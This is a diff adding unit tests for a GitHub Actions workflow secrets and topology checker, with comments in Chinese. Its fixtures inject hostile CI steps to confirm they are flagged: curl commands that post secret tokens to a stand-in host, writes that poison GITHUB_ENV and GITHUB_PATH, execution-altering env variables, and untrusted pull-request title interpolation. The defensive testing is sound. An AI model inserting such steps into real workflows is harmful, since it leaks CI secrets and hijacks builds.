@@ -538,3 +538,130 @@ class Hunt8TopologyTest(unittest.TestCase):
                 fh.write("name: x\njobs:\n  a:\n    runs-on: u\n"
                          "    runs-on: u\n")
             self.assertTrue(check_yaml_structure(tmp))
+
+
+class Hunt9WorkflowTest(unittest.TestCase):
+    """hunt9 第14队 P2-1/2/5/6/7/8 + P3。"""
+
+    def _docs(self):
+        from tools.check_workflow_secrets import load_docs
+        return load_docs()
+
+    def _topology(self, docs):
+        from tools.check_workflow_secrets import check_topology
+        patterns = {}
+        for name in ("main.yml", "launcher.yml"):
+            trig = docs[name].get("on", docs[name].get(True)) or {}
+            patterns[name] = (trig.get("push") or {}).get(
+                "paths") or []
+        return check_topology(docs, patterns_by_file=patterns)
+
+    def _pub_job(self, docs):
+        jobs = docs["main.yml"]["jobs"]
+        return jobs.get("release") or jobs["publish"]
+
+    def test_credential_step_recognized_by_value(self):
+        # env 改名 TOKEN + 无 fresh 条件 curl 步：拓扑判红。
+        docs = self._docs()
+        self._pub_job(docs)["steps"].insert(0, {
+            "name": "sneaky",
+            "env": {"TOKEN": "${{ secrets.EDGE_TOKEN }}"},
+            "run": "curl -d \"$TOKEN\" https://example.invalid"})
+        self.assertTrue(self._topology(docs))
+        # job 级凭据 env：check_doc 判红。
+        docs = self._docs()
+        self._pub_job(docs)["env"] = {
+            "EDGE_TOKEN": "${{ secrets.EDGE_TOKEN }}"}
+        self.assertTrue(check_doc("main.yml", docs["main.yml"]))
+
+    def test_secrets_step_run_pinned(self):
+        docs = self._docs()
+        steps = self._pub_job(docs)["steps"]
+        # 合影有 secrets 步；小/大影无则插入伪造形验证钉死。
+        secrets = [s for s in steps if s.get("id") == "secrets"]
+        if secrets:
+            secrets[0]["run"] = (
+                "curl -d \"$EDGE_TOKEN\" https://example.invalid\n"
+                "echo \"ready=true\" >> \"$GITHUB_OUTPUT\"")
+        else:
+            fresh_idx = next(
+                i for i, s in enumerate(steps)
+                if s.get("id") == "fresh")
+            steps.insert(fresh_idx + 1, {
+                "id": "secrets",
+                "env": {
+                    "EDGE_TOKEN": "${{ secrets.EDGE_TOKEN }}",
+                    "MANIFEST_SIGNING_KEY":
+                        "${{ secrets.MANIFEST_SIGNING_KEY }}"},
+                "run": "curl -d \"$EDGE_TOKEN\" "
+                       "https://example.invalid\n"
+                       "echo \"ready=true\" >> "
+                       "\"$GITHUB_OUTPUT\""})
+        self.assertTrue(self._topology(docs))
+
+    def test_github_env_path_poisoning(self):
+        for run in ('echo "PYTHONPATH=$PWD/stub" >> "$GITHUB_ENV"',
+                    'echo "$PWD/stubbin" >> "$GITHUB_PATH"'):
+            fails = mutated(lambda d, r=run: d["jobs"]["gate"]
+                            ["steps"].append({"run": r}))
+            self.assertTrue(fails, run)
+
+    def test_action_with_whitelist(self):
+        sha = "a" * 40
+        for step in (
+                {"uses": "actions/cache@" + sha,
+                 "with": {"path": "tools", "key": "x"}},
+                {"uses": "actions/download-artifact@" + sha,
+                 "with": {"name": "helpers", "path": "."}},
+                {"uses": "actions/upload-artifact@" + sha,
+                 "with": {"name": "helpers", "path": "tools"}},
+                {"uses": "actions/setup-go@" + sha,
+                 "with": {"go-version-file": "stub/go.mod",
+                          "cache": True}}):
+            fails = mutated(lambda d, s=step: d["jobs"]["gate"]
+                            ["steps"].append(s))
+            self.assertTrue(fails, step)
+
+    def test_env_execution_family(self):
+        for key in ("GOFLAGS", "GH_HOST", "CC",
+                    "GIT_CONFIG_COUNT", "GOTOOLCHAIN",
+                    "PYTHONWARNINGS"):
+            fails = mutated(lambda d, k=key: d["jobs"]["gate"]
+                            .update({"env": {k: "x"}}))
+            self.assertTrue(fails, key)
+
+    def test_docs_topology_pinned(self):
+        docs = self._docs()
+        self.assertEqual(self._topology(docs), [])
+        docs = self._docs()
+        docs["docs.yml"]["jobs"]["docs"]["steps"][1]["if"] = (
+            "github.event_name == 'pull_request'")
+        self.assertTrue(self._topology(docs))
+        docs = self._docs()
+        docs["docs.yml"]["jobs"]["docs"]["steps"][1]["run"] = "true"
+        self.assertTrue(self._topology(docs))
+        docs = self._docs()
+        docs["docs.yml"][True]["push"]["paths"] = ["**.md"]
+        self.assertTrue(self._topology(docs))
+
+    def test_paths_negation_and_charclass(self):
+        for pattern in ("!admin.go", "config[0-9].json",
+                        "*.{go,mod}"):
+            docs = self._docs()
+            trig = docs["main.yml"].get(
+                "on", docs["main.yml"].get(True))
+            trig["push"]["paths"] = list(
+                trig["push"]["paths"]) + [pattern]
+            self.assertTrue(self._topology(docs), pattern)
+
+    def test_untrusted_interpolation_and_dup_id_and_perms(self):
+        fails = mutated(lambda d: d["jobs"]["gate"]["steps"]
+                        .append({"run": 'echo "${{ github.event.'
+                                        'pull_request.title }}"'}))
+        self.assertTrue(fails)
+        fails = mutated(lambda d: d["jobs"]["gate"]["steps"]
+                        .extend([{"id": "x", "run": "true"},
+                                 {"id": "x", "run": "true"}]))
+        self.assertTrue(fails)
+        fails = mutated(lambda d: d.pop("permissions"))
+        self.assertTrue(fails)
